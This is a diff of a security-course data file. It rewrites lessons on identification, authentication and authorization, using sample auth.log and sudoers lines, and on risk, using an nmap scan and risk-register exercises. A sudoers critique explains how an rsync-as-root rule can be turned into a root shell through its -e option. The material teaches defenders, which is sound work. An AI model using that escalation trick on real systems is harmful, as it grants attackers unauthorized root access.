-          simple: { title: "Claim, prove, permit", svg: `<svg viewBox="0 0 720 140" xmlns="http://www.w3.org/2000/svg"><rect x="40" y="40" width="190" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="135" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">IDENTIFY</text><rect x="265" y="40" width="190" height="60" fill="none" stroke="hsl(142 76% 36%)"/><text x="360" y="76" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="14">AUTHENTICATE</text><rect x="490" y="40" width="190" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="585" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">AUTHORIZE</text></svg>` },
-          artifact: {
-            caption: "/var/log/auth.log — one identity, three decision points",
-            type: "log",
-            body: `May 12 09:14:02 app01 sshd[2101]: Accepted publickey for svc_backup from 10.0.0.40 port 55122 ssh2: RSA SHA256:3kQ9...\nMay 12 09:14:02 app01 sshd[2101]: pam_unix(sshd:session): session opened for user svc_backup(uid=998)\n<span class="err">May 12 09:14:10 app01 sudo: pam_unix(sudo:auth): authentication failure; user=svc_backup</span>\n<span class="hl">May 12 09:14:18 app01 sudo: svc_backup : command not allowed ; TTY=pts/1 ; COMMAND=/usr/bin/systemctl restart nginx</span>\nMay 12 09:15:40 app01 sudo: svc_backup : TTY=pts/1 ; PWD=/var/backups ; USER=root ; COMMAND=/usr/bin/rsync`,
-            notes: `<p><span class="an">Read</span>The 09:14:10 line is an <strong>authentication</strong> failure — the password typed at the sudo prompt was wrong. The 09:14:18 line is different: the password was accepted, but sudo policy rejects <strong>/usr/bin/systemctl</strong> — an <strong>authorization</strong> decision. Same identity, two distinct gates, two different fixes.</p>`,
+          "id": "aaa",
+          "title": "Identification, authentication & authorization",
+          "mins": 12,
+          "puzzle": {
+            "q": "An admin locked down a service account by setting its login shell to /usr/sbin/nologin, then saw this in auth.log the next morning:\nMay 13 02:00:01 app01 sudo: svc_backup : USER=root ; COMMAND=/usr/bin/rsync ...\nWhy did the command still run as root?",
+            "hint": "Does a login shell stop scheduled jobs or sudo rules, or only interactive logins?",
+            "answer": "Setting /usr/sbin/nologin only blocks interactive shell logins (like typing a password at a terminal). Automated jobs and sudo still read /etc/sudoers, where svc_backup was still allowed to run rsync as root."
           },
-          diagram: {
-            title: "Three gates, evaluated in order",
-            svg: `<svg viewBox="0 0 720 160" role="img" xmlns="http://www.w3.org/2000/svg"><rect x="20" y="55" width="150" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="95" y="77" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">Identification</text><text x="95" y="94" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">claim: svc_backup</text><line x1="170" y1="80" x2="215" y2="80" stroke="hsl(217 32% 30%)"/><polygon points="215,80 205,75 205,85" fill="hsl(217 32% 30%)"/><rect x="215" y="55" width="150" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="290" y="77" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">Authentication</text><text x="290" y="94" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">PAM: prove it</text><line x1="365" y1="80" x2="410" y2="80" stroke="hsl(217 32% 30%)"/><polygon points="410,80 400,75 400,85" fill="hsl(217 32% 30%)"/><rect x="410" y="55" width="150" height="50" fill="none" stroke="hsl(142 76% 36%)"/><text x="485" y="77" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="12">Authorization</text><text x="485" y="94" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">sudoers: what may run</text><line x1="560" y1="80" x2="605" y2="80" stroke="hsl(217 32% 30%)"/><polygon points="605,80 595,75 595,85" fill="hsl(217 32% 30%)"/><rect x="605" y="55" width="95" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="652" y="77" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">Accounting</text><text x="652" y="94" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">auth.log</text></svg>`,
+          "analogy": {
+            "model": "Think of AAA like entering a concert venue: saying your name at the door is identification, showing your photo ID is authentication, checking your wristband for backstage access is authorization, and the ticket scanner log is accounting.",
+            "breaks": "At a venue, you usually check in once at the front gate. On a server, different tools check different gates. SSH might accept your key to let you in, while sudo still checks its own rule file before letting you run a specific command."
           },
-          recall: `Claim (username) != proof (PAM) != permission (sudoers). 'authentication failure' means bad proof; 'command not allowed' means good proof, denied command.`,
-          quiz: [
-            { q: "The log shows 'command not allowed ; TTY=pts/1 ; COMMAND=/usr/bin/systemctl restart nginx' for svc_backup. Did authentication succeed for that command attempt?", o: ["No — PAM rejected the password at 09:14:18, so nothing ran", "Yes — the failure is authorization; sudo policy does not allow systemctl for this user", "Yes — sshd accepted the key, so all later commands inherit that approval automatically", "Cannot tell — sudo never logs whether authentication happened"], a: 1, why: "A 'command not allowed' entry means sudo evaluated its policy, which only happens after authentication already succeeded.", d: {"0":"Tempting because 'nothing ran' matches the visible outcome — but the 09:14:18 line exists precisely because PAM ACCEPTED a password at the sudo prompt and policy then denied the command. Two different failure types share one minute here.","2":"Tempting because SSH's success did happen — but inherited approval is not how sudo works: each sudo invocation re-authenticates and re-authorizes on its own. The 09:14:02 line proves the login, nothing more.","3":"Tempting because the log line is terse — but sudo logs its decisions reliably, and this line's vocabulary ('command not allowed') already tells you authentication succeeded. Read the denial's wording before declaring the log silent."} },
-            { q: "svc_backup holds uid 998 on this host. Which artifact line proves its identity was verified rather than merely claimed?", o: ["The session opened line — a session implies a password check happened", "The 'Accepted publickey for svc_backup' line — the key proof matched the account", "The 'USER=root' field — sudo vouches for the target identity", "The TTY=pts/1 field — a terminal proves interactive verification"], a: 1, why: "Publickey acceptance is the verification event; a session record and a target-user field both describe claims, not proof.", d: {"0":"Tempting because a session record feels like proof — but 'session opened' describes what happened AFTER verification; it is not the verification event itself. Look for the line that names the credential check.","2":"This is the verification event: the key proof matched the account, which is authentication succeeding. Every other line describes claims, targets, or consequences.","3":"Tempting because a terminal implies a human typed something — but a TTY allocation proves nothing about credential checks; scripts get TTYs too. Verification evidence must name the method and the match."} },
-            { q: "An admin proposes granting svc_backup sudo rights for systemctl restart nginx to silence the 09:14:18 line. What kind of change is that?", o: ["An authentication change — svc_backup will now present a stronger key", "An authorization change — the set of commands sudo will approve grows", "An identification change — the account receives a new uid", "An accounting change — sudo will log a different command format"], a: 1, why: "The password worked and the denial came from policy, so the fix lives in sudoers, not in PAM or the key material.", d: {"0":"Tempting because the user will type the same password — but nothing about the credential changes; what changes is which commands policy will accept. Match the fix to the gate that issued the denial.","2":"This names the right gate: the denial came from policy after successful proof, so widening the approved command set in sudoers is the fix — an authorization change.","3":"Tempting because identity and permissions intertwine — but uid is untouched; the account is the same, its allowed command set grew. Identification never enters this change."} },
-            {"q":"The audit finds svc_backup's sudo grant was widened last quarter from 'rsync only' to '(root) NOPASSWD: ALL', and through it an attacker read /etc/shadow. Classifying with the CIA triad lesson's vocabulary and this lesson's gates: which property failed, and which gate let it through?","o":["Availability — the shadow file was briefly locked during the read","Integrity — the file's contents were modified by the read","Confidentiality — a root-readable file's contents reached an unauthorized identity through an over-broad authorization grant","None — the sudo log recorded the access, which closes the loop on the incident"],"a":2,"why":"The read changed nothing and broke nothing — the failure is disclosure to an identity that an over-broad authorization grant made 'authorized'. Classification and gate analysis are separate questions: the leg is confidentiality, and the gate that let it through is authorization, not authentication — the account proved itself fine.","d":{"0":"Tempting because 'root file' suggests system disruption — but nothing became unreachable; availability describes reachability for the right people, which was never harmed. The file was READ, not locked.","1":"Tempting because 'root-level access' sounds like modification — but a read alters no bytes; the file is exactly what it was. Access and change are different verbs, and the triad keys on the verb.","3":"Tempting because the log line exists — but a recorded disclosure is still a disclosure; accounting proves the event happened, it does not undo the property that was violated. Ask what the event cost, not whether it was noted."}},
-          ],
+          "practice": {
+            "worked": "Look at the 09:14:18 sudo line: 'svc_backup : command not allowed ; COMMAND=/usr/bin/systemctl restart nginx'. Step 1: Identify who acted (svc_backup). Step 2: Ask if authentication failed. No, sudo only checks command rules after accepting who is calling. Step 3: 'command not allowed' means sudoers policy blocked systemctl. Result: this is an authorization failure, not a password or key failure.",
+            "step2": "Look at the first two lines at 09:14:02: 'Accepted publickey for svc_backup' and 'session opened for user svc_backup(uid=998)'. Which of those two lines actually proves authentication succeeded?",
+            "step2sol": "The 'Accepted publickey for svc_backup' line proves authentication. It shows the SSH key matched the account. 'session opened' only records that the session started afterward.",
+            "step3": "An admin wants to stop the 09:14:18 denial by editing /etc/sudoers to allow systemctl restart nginx. Name which AAA gate they are changing, and name one risk of widening it too far.",
+            "step3sol": "They are changing authorization (what svc_backup is permitted to run). The risk is privilege creep: if they allow all of systemctl instead of one exact command, a compromised backup account could stop security services or run arbitrary units.",
+            "blank": "Walk through the artifact log from top to bottom and map each line to Identification, Authentication, Authorization, or Accounting in one short sentence per line."
+          },
+          "critique": {
+            "brief": "Ops approved this sudoers rule for a backup service account. Spot the hidden danger.",
+            "code": "# /etc/sudoers.d/svc_backup - reviewed and approved by ops\nsvc_backup ALL=(root) NOPASSWD: /usr/bin/rsync\n# note: rsync only copies files, it cannot open a shell",
+            "fix": "The comment is wrong: rsync has a -e flag that runs any shell command you pass to it (for example, rsync -e 'sh -c ...'). Because the rule allows /usr/bin/rsync with any arguments as root, anyone who compromises svc_backup gets an instant root shell. Fix: restrict the exact arguments allowed or wrap the backup in a root-owned script with fixed paths."
+          },
+          "intro": "<p>Every access check follows three steps in order: <strong>Identification</strong> (claiming who you are), <strong>Authentication</strong> (proving it), and <strong>Authorization</strong> (checking what you are allowed to do). <strong>Accounting</strong> logs the whole sequence. When access fails, knowing which step rejected the user tells you exactly which config file to check.</p>",
+          "explain": "<div class=\"explain\"><h4>The four gates in order</h4><p>Security logs make much more sense when you separate the four steps of <strong>AAA</strong> (plus identification):</p><ul><li><strong>Identification</strong>: stating a username or account ID (like <code>svc_backup</code> or UID 998). Anyone can claim a name.</li><li><strong>Authentication</strong>: proving you own that identity using something you know (password), something you have (SSH key or hardware token), or something you are (biometrics).</li><li><strong>Authorization</strong>: checking policy to see what that verified user is allowed to do (for example, which commands <code>sudoers</code> permits).</li><li><strong>Accounting</strong>: writing down what happened (timestamps, usernames, source IPs, and commands) in logs like <code>auth.log</code>.</li></ul><h4>Reading the log lines</h4><p>In Linux, <code>sshd</code> (the SSH login service) handles remote login authentication, while <code>PAM</code> (Pluggable Authentication Modules) opens the session and checks account rules. Later, when the user runs <code>sudo</code>, Linux checks <code>/etc/sudoers</code> for authorization. A log line saying <code>command not allowed</code> means authentication already succeeded, and authorization blocked the command.</p><h4>Common traps</h4><ul><li>A <code>session opened</code> line means login finished, not how the user proved their identity. Look one line earlier for <code>Accepted publickey</code> or <code>Accepted password</code>.</li><li>Giving a service account <code>NOPASSWD: ALL</code> in sudoers skips password prompts and grants full root control. Always limit commands to the exact path and arguments needed.</li><li>Accounting logs an incident, but logging alone never stops a breach.</li></ul></div>",
+          "simple": {
+            "title": "Claim, prove, permit",
+            "svg": "<svg viewBox=\"0 0 720 140\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"40\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"135\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">IDENTIFY</text><rect x=\"265\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"360\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"14\">AUTHENTICATE</text><rect x=\"490\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"585\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">AUTHORIZE</text></svg>"
+          },
+          "artifact": {
+            "caption": "/var/log/auth.log: one identity, three decision points",
+            "type": "log",
+            "body": "May 12 09:14:02 app01 sshd[2101]: Accepted publickey for svc_backup from 10.0.0.40 port 55122 ssh2: RSA SHA256:3kQ9...\nMay 12 09:14:02 app01 sshd[2101]: pam_unix(sshd:session): session opened for user svc_backup(uid=998)\n<span class=\"err\">May 12 09:14:10 app01 sudo: pam_unix(sudo:auth): authentication failure; user=svc_backup</span>\n<span class=\"hl\">May 12 09:14:18 app01 sudo: svc_backup : command not allowed ; TTY=pts/1 ; COMMAND=/usr/bin/systemctl restart nginx</span>\nMay 12 09:15:40 app01 sudo: svc_backup : TTY=pts/1 ; PWD=/var/backups ; USER=root ; COMMAND=/usr/bin/rsync",
+            "notes": "<p><span class=\"an\">Read</span>The 09:14:10 line is an <strong>authentication</strong> failure: the password typed at the sudo prompt was wrong. The 09:14:18 line is different: the password was accepted, but sudo policy rejects <strong>/usr/bin/systemctl</strong>: an <strong>authorization</strong> decision. Same identity, two distinct gates, two different fixes.</p>"
+          },
+          "diagram": {
+            "title": "Three gates, evaluated in order",
+            "svg": "<svg viewBox=\"0 0 720 160\" role=\"img\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"20\" y=\"55\" width=\"150\" height=\"50\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"95\" y=\"77\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">Identification</text><text x=\"95\" y=\"94\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">claim: svc_backup</text><line x1=\"170\" y1=\"80\" x2=\"215\" y2=\"80\" stroke=\"hsl(217 32% 30%)\"/><polygon points=\"215,80 205,75 205,85\" fill=\"hsl(217 32% 30%)\"/><rect x=\"215\" y=\"55\" width=\"150\" height=\"50\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"290\" y=\"77\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">Authentication</text><text x=\"290\" y=\"94\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">PAM: prove it</text><line x1=\"365\" y1=\"80\" x2=\"410\" y2=\"80\" stroke=\"hsl(217 32% 30%)\"/><polygon points=\"410,80 400,75 400,85\" fill=\"hsl(217 32% 30%)\"/><rect x=\"410\" y=\"55\" width=\"150\" height=\"50\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"485\" y=\"77\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"12\">Authorization</text><text x=\"485\" y=\"94\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">sudoers: what may run</text><line x1=\"560\" y1=\"80\" x2=\"605\" y2=\"80\" stroke=\"hsl(217 32% 30%)\"/><polygon points=\"605,80 595,75 595,85\" fill=\"hsl(217 32% 30%)\"/><rect x=\"605\" y=\"55\" width=\"95\" height=\"50\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"652\" y=\"77\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">Accounting</text><text x=\"652\" y=\"94\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">auth.log</text></svg>"
+          },
+          "recall": "Identify = claim a name, Authenticate = prove it, Authorize = check permissions, Account = log it. Check which gate failed before editing config.",
+          "quiz": [
+            {
+              "q": "The log shows 'command not allowed ; TTY=pts/1 ; COMMAND=/usr/bin/systemctl restart nginx' for svc_backup. Did authentication succeed?",
+              "o": [
+                "No: PAM rejected the password at 09:14:18, so nothing ran",
+                "Yes: this is an authorization denial because sudo policy blocks systemctl for this user",
+                "Yes: SSH accepted the key earlier, so sudo automatically approves every command",
+                "Cannot tell: sudo never logs whether a command was allowed or denied"
+              ],
+              "a": 1,
+              "why": "'command not allowed' is sudo's authorization message: it knows who the user is, and policy forbids that specific command.",
+              "d": {
+                "0": "A password failure logs an authentication failure, not 'command not allowed'.",
+                "2": "SSH only handles login. Sudo checks its own authorization rules for each privileged command.",
+                "3": "Sudo explicitly logs 'command not allowed' whenever policy rejects a command."
+              }
+            },
+            {
+              "q": "svc_backup has UID 998 on this server. Which log line proves its identity was actually verified rather than just claimed?",
+              "o": [
+                "The 'session opened' line, because sessions only open after a password check",
+                "The 'Accepted publickey for svc_backup' line, because the SSH key proof matched the account",
+                "The 'USER=root' field, because sudo vouches for the target account",
+                "The 'TTY=pts/1' field, because a terminal proves a human typed a password"
+              ],
+              "a": 1,
+              "why": "'Accepted publickey' is the exact authentication event showing cryptographic proof matched svc_backup.",
+              "d": {
+                "0": "'session opened' happens after authentication and does not tell you how the user was verified.",
+                "2": "'USER=root' only names the target account sudo tried to switch into, not how svc_backup proved its identity.",
+                "3": "A TTY just means a terminal device was attached; it does not prove authentication succeeded."
+              }
+            },
+            {
+              "q": "An admin edits /etc/sudoers so svc_backup is allowed to run 'systemctl restart nginx'. Which AAA function did they change?",
+              "o": [
+                "Authentication: svc_backup now uses a stronger SSH key",
+                "Authorization: the list of commands sudo allows for svc_backup grew",
+                "Identification: the account received a new username and UID",
+                "Accounting: sudo now writes logs in a different format"
+              ],
+              "a": 1,
+              "why": "Changing which commands an account can run updates authorization policy.",
+              "d": {
+                "0": "Nothing changed about how svc_backup proves its identity at login.",
+                "2": "The account name and UID stayed exactly the same.",
+                "3": "Sudo's logging behavior did not change; only the allowed command list changed."
+              }
+            },
+            {
+              "q": "An audit finds svc_backup's sudo rule was widened to '(root) NOPASSWD: ALL', and someone used it to read /etc/shadow (the password hash file). Which CIA property broke?",
+              "o": [
+                "Availability: /etc/shadow was locked while it was read",
+                "Integrity: reading the file changed its contents",
+                "Confidentiality: a root-only file was exposed through overly broad authorization",
+                "None: sudo logged the command, so there is no security incident"
+              ],
+              "a": 2,
+              "why": "Reading a restricted root file without legitimate need is a confidentiality breach enabled by weak authorization.",
+              "d": {
+                "0": "Reading a file does not make the system or file unavailable.",
+                "1": "The file was only read, not modified, so integrity was not broken.",
+                "3": "Logging the breach (accounting) helps you detect it, but the secret hashes were still exposed."
+              }
+            }
+          ]
         },
         {
-          id: "risk", title: "Threats, vulnerabilities & risk", mins: 10,
-          puzzle: {"q":"A scanner ran Monday and found nothing alarming on web01. Wednesday the same host was owned through a flaw published the previous Friday. The Monday report said 'clean'. What did clean actually mean?\nMon: nmap -sV 203.0.113.50 -> 3 ports open, no banner changes\nWed: incident - webshell at /var/www/uploads","hint":"A scan measures the world at one instant. What changed between Monday and Friday afternoon?","answer":"Clean meant 'no known weakness was exposed at scan time' — the CVE did not exist publicly until Friday, so Monday's snapshot could not have seen it. Risk is a standing property — weakness plus exposure — not a property of the latest report. This lesson separates the standing risk from the point-in-time measurement."},
-          analogy: {"model":"Risk is crossing a busy road blindfolded: the traffic is the threat, the blindfold is the vulnerability, how fast cars come is likelihood, and the hospital bill is impact. Each term is priced separately before you decide whether to cross.","breaks":"A road has one crossing and one you; attack surface is every open port, account, and dependency at once, and threats are not traffic in predictable lanes — they adapt to whatever you defend. And traffic never reads your risk register: accepting the risk does not slow the cars."},
-          practice: {"worked":"Take the artifact's 3306 line: 'mysql MySQL 5.7.40' open on a public address. Narrate the risk sizing: (1) Name the weakness — 5.7 is end of life, so known flaws will never be patched: the vulnerability. (2) Name the exposure — the port answers on a public IP, so every internet scanner can reach it: this multiplies likelihood. (3) Name the threat — opportunistic scanning botnets, constant and untargeted. (4) Only now score: likelihood high, impact database compromise. Signal: a scan line supplies facts; it becomes a risk only after you supply weakness, exposure, and threat.","step2":"Now the 3389 line: 'ms-wbt-server? Microsoft Terminal Services (proxy to 10.0.4.11)'. Weakness and threat are settled — RDP is probed constantly and success means full host access. Complete only the missing piece: what does the question mark in the banner tell you about the exposure assessment, and why does that uncertainty raise rather than lower the risk?","step2sol":"The ? means nmap could not fingerprint the service — something answers on 3389, but nobody knows what. Unknown services are unmanaged attack surface: you cannot patch, firewall, or monitor what you have not identified, so the uncertainty itself raises risk until someone names the process behind the port.","step3":"Half-done: management accepts the finding and asks for the treatment decision on the EOL MySQL. You have ruled out accept (no owner signature) and avoid (the database is needed). Finish it: choose between mitigate and transfer for THIS exposure, give the concrete action, and write the register line that records it.","step3sol":"Mitigate: move MySQL off the public address — bind to the internal network or firewall 3306 to app hosts only — and schedule the upgrade off 5.7; closing exposure costs hours, upgrading costs weeks. Register line: 'MySQL 5.7.40 on public 203.0.113.50:3306 — mitigation: restrict to internal, upgrade by Q3 — owner: dba-team — review: 2026-09-01'. Insurance (transfer) pays losses but does not reduce this likelihood.","blank":"You are handed the artifact scan plus one fact: 'the 3389 proxy was installed by a contractor in March, purpose unknown.' Write the risk-register entry yourself: asset, vulnerability, threat, likelihood with one reason, impact with one reason, chosen treatment with its concrete first action, and the review date you would set."},
-          critique: {"brief":"A teammate drafted the quarterly risk-register review policy below. One clause will turn neglect into official-looking acceptance.","code":"RISK REGISTER POLICY v1\n- All findings reviewed quarterly by the security team.\n- Findings not re-confirmed within 90 days are\n  automatically moved to status: ACCEPTED, to keep\n  the register current and auditable.","fix":"The flaw is the auto-accept clause: acceptance is a conscious, owned, signed decision with a review date — the exact opposite of 'nobody looked at this for 90 days'. The assumption that broke it: a stale register is worse than a wrong one, so silence should resolve to the safest-looking status; in reality silence resolves to unowned risk wearing an approval badge. Fix: stale findings escalate to 'ESCALATED — owner required' with a deadline, and only a named owner's explicit sign-off sets ACCEPTED, ideally with an expiry."},
-          intro: `<p>A <strong>vulnerability</strong> is a weakness that exists in your system; a <strong>threat</strong> is anything that can act on it; <strong>risk</strong> is roughly likelihood times impact of the two meeting. Exposure widens the attack surface, so an old service on a public address is a concrete risk before anything has happened. Scans do not prove compromise — they size the problem.</p>`,
-          explain: `<div class="explain"><h4>What risk management is for</h4><p>You cannot eliminate every weakness, so security spending must be ranked. The vocabulary: an asset is anything valuable; a vulnerability is a weakness in an asset; a threat is any actor or event that can harm it; exposure is how reachable that weakness is; risk is the combination, conventionally likelihood times impact. A scan finding is a vulnerability with measured exposure — it says nothing yet about compromise. An unpatched, end-of-life database answering on a public address is a real risk the moment it listens; nothing needs to have happened.</p><h4>Scoring in practice</h4><p>Qualitative scoring uses low/medium/high matrices and is fast enough for whole inventories. Quantitative scoring multiplies annual rate of occurrence by loss per event into annualized loss expectancy, which is what budget conversations need. CVSS scores a single vulnerability's severity from 0 to 10, but severity is not risk: a critical-scored flaw on an isolated internal host can rank below a medium one on the internet-facing edge. The ranked output — likelihood and impact per environment, with an owner and a decision — is what a risk register records.</p><h4>Four ways to treat risk</h4><ul><li>Mitigate: patch the service, close the port, add the control.</li><li>Transfer: insure against it or outsource the function to a party better equipped to carry it.</li><li>Avoid: retire the legacy system entirely, removing the risk with it.</li><li>Accept: document a conscious, signed decision with an expiry date. Acceptance without a signature and a review date is neglect wearing a badge.</li></ul><h4>Pitfalls and exam traps</h4><ul><li>Threat versus vulnerability is the classic exam pair: the scanner probing the host is the threat; the end-of-life build answering is the vulnerability.</li><li>No incident yet is evidence of luck, not of low risk — absence of events does not lower likelihood.</li><li>Exposure multiplies likelihood: the same weakness behind a firewall is a smaller risk than the same weakness bound to every interface.</li><li>A CVE with no reachable path is a vulnerability with near-zero risk; scoring tools that ignore context misrank the queue.</li></ul></div>`,
-          simple: { title: "Threat meets weakness", svg: `<svg viewBox="0 0 720 140" xmlns="http://www.w3.org/2000/svg"><rect x="40" y="40" width="190" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="135" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">THREAT</text><rect x="265" y="40" width="190" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">VULNERABILITY</text><rect x="490" y="40" width="190" height="60" fill="none" stroke="hsl(142 76% 36%)"/><text x="585" y="76" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="14">RISK</text></svg>` },
-          artifact: {
-            caption: "nmap -sV scan of web01 (203.0.113.50)",
-            type: "terminal",
-            body: `$ nmap -sV 203.0.113.50\nStarting Nmap 7.94 ( https://nmap.org )\nPORT      STATE SERVICE  VERSION\n22/tcp    open  ssh      OpenSSH 9.2p1 Debian\n80/tcp    open  http     nginx 1.22.1\n443/tcp   open  ssl/http nginx 1.22.1\n<span class="err">3306/tcp  open  mysql    MySQL 5.7.40</span>\n<span class="hl">3389/tcp  open  ms-wbt-server? Microsoft Terminal Services (proxy to 10.0.4.11)</span>\nNmap done: 1 IP address (1 host up) scanned in 12.84 seconds`,
-            notes: `<p><span class="an">Read</span>A database service on a public address, running an end-of-life 5.7 release, is unpatched and externally reachable — weakness plus exposure. The forwarded RDP port is the highest-likelihood target: internet-facing 3389 is probed constantly. Neither line proves compromise; they size the <strong>risk</strong>.</p>`,
+          "id": "risk",
+          "title": "Threats, vulnerabilities & risk",
+          "mins": 10,
+          "puzzle": {
+            "q": "A vulnerability scanner ran Monday and found nothing alarming on web01. Wednesday, web01 was hacked using a bug published the previous Friday. Monday's report said '0 criticals'. Why did Monday's clean scan miss it?",
+            "hint": "How does a scanner know a software version is vulnerable?",
+            "answer": "Scanners only flag bugs already in their plugin database. If the scanner's rules had not been updated since Friday's disclosure, the vulnerability was already there on Monday, just invisible to an outdated scan."
           },
-          recall: `Vulnerability = the weakness (EOL MySQL build). Threat = the actor (internet scanners). Risk = likelihood x impact when they meet. Exposure multiplies both.`,
-          quiz: [
-            { q: "Your scan shows MySQL 5.7.40 answering on 3306 on a public IP. Which statement sizes the risk correctly?", o: ["No risk — the scan found no exploit running, so the port is effectively closed", "Real risk — an unpatched, end-of-life database service is exposed to the internet", "Threat only — without a named attacker there is no risk to report", "Availability risk only — MySQL cannot lose data over the network"], a: 1, why: "Risk exists the moment a weakness meets exposure; 'nothing happened yet' describes luck, not absence of risk.", d: {"0":"Tempting because 'no exploit observed' sounds like evidence of safety — but it is a statement about the scan, not the world. The port answers publicly; weakness and exposure both already exist, and nothing needs to run yet for risk to be real.","2":"Tempting because risk registers do want named actors — but threats include anonymous botnet scanning, and likelihood comes from volume, not from a name you can point at. Demand for a named attacker confuses attribution with risk.","3":"Tempting because databases do hold confidential data — but filtering risk by triad category before scoring skips the actual computation. Score likelihood times impact; the category describes the impact's flavor, not its existence."} },
-            { q: "A teammate says 'nothing ever happened, so the 3389 exposure was fine.' Using the artifact, what is the cleanest rebuttal?", o: ["RDP on 3389 is encrypted, so the exposure carried no real downside", "Likelihood was high — internet-facing RDP is constantly probed, and impact is full host access", "The proxy target 10.0.4.11 was internal, so nothing was actually exposed", "Risk only applies after a CVE is published for the exact 3389 banner"], a: 1, why: "Risk combines likelihood and impact; both were high regardless of outcome, which is what a scan measures and an absence of incidents does not.", d: {"0":"Tempting because encryption sounds like protection — but RDP's risk is that successful login yields the whole machine; confidentiality of the wire was never the exposure in question.","2":"This is the cleanest rebuttal because it prices both terms: likelihood from constant probing, impact from full host access — and 'nothing happened yet' speaks to neither.","3":"Tempting because internal targets feel safer — but the proxy makes an external foothold a tunnel inward, which is worse. Check what 'nothing exposed' would even require before accepting it."} },
-            { q: "Which pairing puts threat and vulnerability in the right columns for this scan?", o: ["Threat: the unpatched MySQL 5.7 build — Vulnerability: the attacker scanning 203.0.113.50", "Threat: an internet scanner probing the host — Vulnerability: the EOL MySQL build answering on 3306", "Threat: nginx 1.22.1 on port 80 — Vulnerability: OpenSSH 9.2p1 on port 22", "Threat: the open 443 listener — Vulnerability: encrypted TLS traffic leaving the host"], a: 1, why: "The scanner is the actor acting on the system; the weak build is the property of the system being acted on.", d: {"0":"This swaps the columns exactly — the build is a property of the host, the scanner is the actor. Test any pairing with one question: which side acts, and which side is acted upon?","2":"Tempting because both are real services from the scan — but neither is current-version nginx nor OpenSSH the weakness here; the flagged weakness is the EOL build. The pairing must involve the line the scan actually flagged.","3":"Tempting because both halves mention 443 and TLS — but an open listener is exposure, not an actor, and encrypted traffic leaving is not a weakness. Neither column survives the actor-versus-property test."} },
-            {"q":"Your register lists 'exposed RDP on 3389 — likelihood: high'. Someone proposes hardening the VPN with MFA so 3389 is only reachable post-authentication, and asks to mark the risk 'LOW — MFA covers it'. Using this lesson's equation, what does MFA actually change?","o":["It removes the vulnerability — authenticated hosts cannot be attacked","It lowers likelihood by raising the authentication bar, while the weakness and the public exposure of 3389 remain exactly as they were","It transfers the risk to the identity provider, removing it from this register","It converts the risk from likelihood-driven to impact-driven"],"a":1,"why":"MFA is a control on the authentication gate: it shrinks the set of attackers who can complete a login, which is the likelihood term. The exposed listener and the impact of a successful RDP session are untouched — which is why the register entry may be downgraded, but not to 'eliminated', and the note's reasoning must name which term moved.","d":{"0":"Tempting because MFA feels like a fix for everything behind it — but authentication never patches the service; the RDP weakness persists behind the gate. Controls attack one term of the equation, not the weakness itself.","2":"Tempting because the identity provider does become critical — but nothing changed hands contractually or structurally; if the IdP is breached, the exposure returns instantly. Sharing a failure mode is not transferring a risk.","3":"Tempting because the numbers would move — but impact is what a successful RDP login costs (full host access), and MFA does not change that cost at all. It changes how often anyone gets that far: a likelihood effect only."}},
-          ],
+          "analogy": {
+            "model": "Think of risk like crossing a busy street blindfolded: oncoming traffic is the threat, the blindfold is the vulnerability, how often cars pass is likelihood, and getting hit is impact.",
